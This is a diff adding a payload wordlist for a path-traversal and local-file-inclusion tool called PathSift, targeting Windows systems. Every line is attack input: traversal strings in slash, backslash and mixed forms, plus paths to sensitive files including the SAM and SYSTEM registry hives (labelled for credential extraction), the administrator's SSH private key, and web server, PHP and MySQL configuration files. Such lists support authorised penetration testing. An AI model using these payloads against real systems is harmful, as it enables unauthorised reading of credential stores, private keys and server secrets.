@@ -1,0 +1,122 @@
+# PathSift – Windows Payload Library
+# Paths that reveal useful content on Windows targets.
+
+# ── win.ini (most reliable Windows LFI indicator) ────────────────────────────
+c:\windows\win.ini
+c:/windows/win.ini
+\windows\win.ini
+/windows/win.ini
+..\windows\win.ini
+..\..\windows\win.ini
+..\..\..\windows\win.ini
+..\..\..\..\windows\win.ini
+../windows/win.ini
+../../windows/win.ini
+../../../windows/win.ini
+../../../../windows/win.ini
+../../../../../windows/win.ini
+../../../../../../windows/win.ini
+c:\winnt\win.ini
+c:/winnt/win.ini
+
+# ── system.ini ───────────────────────────────────────────────────────────────
+c:\windows\system.ini
+c:/windows/system.ini
+\windows\system.ini
+../../../windows/system.ini
+../../../../windows/system.ini
+
+# ── boot.ini ─────────────────────────────────────────────────────────────────
+c:\boot.ini
+c:/boot.ini
+\boot.ini
+../../boot.ini
+../../../boot.ini
+../../../../boot.ini
+c:\winnt\boot.ini
+c:\bootmgr
+
+# ── hosts file ───────────────────────────────────────────────────────────────
+c:\windows\system32\drivers\etc\hosts
+c:/windows/system32/drivers/etc/hosts
+\windows\system32\drivers\etc\hosts
+../../windows/system32/drivers/etc/hosts
+../../../windows/system32/drivers/etc/hosts
+c:\windows\system32\drivers\etc\services
+c:\windows\system32\drivers\etc\networks
+
+# ── SAM / SYSTEM (credential extraction) ─────────────────────────────────────
+c:\windows\repair\sam
+c:/windows/repair/sam
+c:\windows\repair\system
+c:\windows\repair\software
+c:\windows\system32\config\sam
+c:/windows/system32/config/sam
+c:\windows\system32\config\system
+c:\windows\system32\config\software
+c:\windows\system32\config\default
+c:\windows\system32\config\security
+c:\windows\system32\config\appcompat.txt
+
+# ── IIS configuration ─────────────────────────────────────────────────────────
+c:\inetpub\wwwroot\web.config
+c:/inetpub/wwwroot/web.config
+c:\windows\system32\inetsrv\config\applicationhost.config
+c:\inetpub\logs\logfiles\
+c:\windows\microsoft.net\framework\v4.0.30319\config\web.config
+c:\windows\microsoft.net\framework\v4.0.30319\config\machine.config
+c:\windows\microsoft.net\framework64\v4.0.30319\config\web.config
+
+# ── User directories ──────────────────────────────────────────────────────────
+c:\users\administrator\desktop\
+c:\users\administrator\.ssh\id_rsa
+c:\users\administrator\appdata\roaming\
+c:\documents and settings\administrator\desktop\
+c:\documents and settings\administrator\
+
+# ── PHP on Windows ────────────────────────────────────────────────────────────
+c:\php\php.ini
+c:\php5\php.ini
+c:\windows\php.ini
+c:\xampp\php\php.ini
+c:\wamp\bin\php\php5.3.13\php.ini
+c:\wamp64\bin\php\php7.4.26\php.ini
+
+# ── Apache on Windows ─────────────────────────────────────────────────────────
+c:\xampp\apache\conf\httpd.conf
+c:\wamp\bin\apache\apache2.4.46\conf\httpd.conf
+c:\apache\conf\httpd.conf
+c:\program files\apache group\apache\conf\httpd.conf
+c:\program files (x86)\apache group\apache2\conf\httpd.conf
+
+# ── MySQL on Windows ──────────────────────────────────────────────────────────
+c:\xampp\mysql\bin\my.ini
+c:\wamp\bin\mysql\mysql5.7.36\my.ini
+c:\mysql\my.ini
+c:\programdata\mysql\mysql server 8.0\my.ini
+
+# ── Windows logs ──────────────────────────────────────────────────────────────
+c:\windows\debug\netlogon.log
+c:\windows\iis.log
+c:\windows\setuplog.txt
+c:\windows\temp\
+c:\inetpub\logs\logfiles\w3svc1\u_ex*.log
+
+# ── Relative traversal with backslash ────────────────────────────────────────
+..\windows\win.ini
+..\..\windows\win.ini
+..\..\..\windows\win.ini
+..\..\..\..\windows\win.ini
+..\..\..\..\..\windows\win.ini
+..\..\..\..\..\..\windows\win.ini
+
+# ── Mixed slash traversal ─────────────────────────────────────────────────────
+..\../windows/win.ini
+../..\..\windows\win.ini
+..\../..\..\windows\win.ini
+
+# ── With drive letter prefix variations ──────────────────────────────────────
+/c:/windows/win.ini
+/c:\windows\win.ini
+///c:/windows/win.ini
+c|/windows/win.ini
